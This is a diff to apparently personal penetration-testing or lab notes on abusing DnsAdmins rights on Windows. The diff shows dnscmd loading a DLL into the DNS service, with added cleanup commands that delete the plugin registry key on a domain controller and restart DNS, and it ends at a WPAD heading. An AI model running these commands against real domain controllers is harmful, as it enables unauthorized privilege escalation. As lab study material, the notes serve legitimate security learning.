@@ -71,6 +71,14 @@ dnscmd.exe /config /serverlevelplugindll C:\Users\netadm\adduser.dll
 # Restart DNS service to trigger DLL loading
 sc stop dns
 sc start dns
+
+#clean up!! critical
+# Remove the malicious registry key so DNS can start normally
+#the ip there is the domain controller internal ip take note
+reg delete \\10.129.43.9\HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters /v ServerLevelPluginDll
+
+# Start the service again
+sc.exe start dns
 ```
 
 ### Attack Vector 2: WPAD Manipulation
